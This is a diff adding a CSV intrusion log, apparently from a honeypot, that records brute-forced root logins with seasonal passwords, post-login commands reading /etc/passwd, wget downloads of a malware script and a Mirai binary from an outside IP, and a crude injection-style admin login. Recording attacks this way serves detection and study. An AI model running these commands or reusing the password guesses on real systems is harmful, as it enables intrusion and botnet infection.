@@ -1,0 +1,17 @@
+id,timestamp,source_ip,category,attack_type,payload,risk_score
+7,2026-03-29 19:36:12,192.168.106.131,Unauthorized Access,success,User: root | PW: Spring2017,80
+8,2026-03-29 19:36:12,192.168.106.131,Unauthorized Access,success,User: root | PW: Spring2021,80
+9,2026-03-29 19:36:12,192.168.106.131,Unauthorized Access,success,User: root | PW: spring2021,80
+10,2026-03-29 19:36:12,192.168.106.131,Unauthorized Access,success,User: root | PW: Summer2021,80
+11,2026-03-29 19:36:12,192.168.106.131,Unauthorized Access,success,User: root | PW: Spring2021,80
+12,2026-03-29 19:36:12,192.168.106.131,Exploitation,input,whoami,90
+13,2026-03-29 19:36:12,192.168.106.131,Exploitation,input,cat /etc/passwd,90
+14,2026-03-29 19:36:12,192.168.106.131,Exploitation,input,ls -la /rootwget http://example.com/malware_payload.sh,90
+15,2026-03-29 19:36:12,192.168.106.131,Exploitation,input,wget http://91.210.107.11/mirai.x86,90
+16,2026-03-29 19:36:12,127.0.0.1,Web Reconnaissance,HTTP POST,Attempted User: admin Password: 1=1**#&,30
+2,2026-03-29 19:28:15,192.168.106.131,Unauthorized Access,success,User: root | PW: Spring2017,80
+3,2026-03-29 19:28:15,192.168.106.131,Unauthorized Access,success,User: root | PW: Spring2021,80
+4,2026-03-29 19:28:15,192.168.106.131,Unauthorized Access,success,User: root | PW: spring2021,80
+5,2026-03-29 19:28:15,192.168.106.131,Unauthorized Access,success,User: root | PW: Summer2021,80
+6,2026-03-29 19:28:15,127.0.0.1,Web Reconnaissance,HTTP POST,Attempted User: admin Password: 1=1**#&,30
+1,2026-03-29 19:08:08,127.0.0.1,Web Reconnaissance,HTTP POST,Attempted User: admin Password: 1=1**#&,30
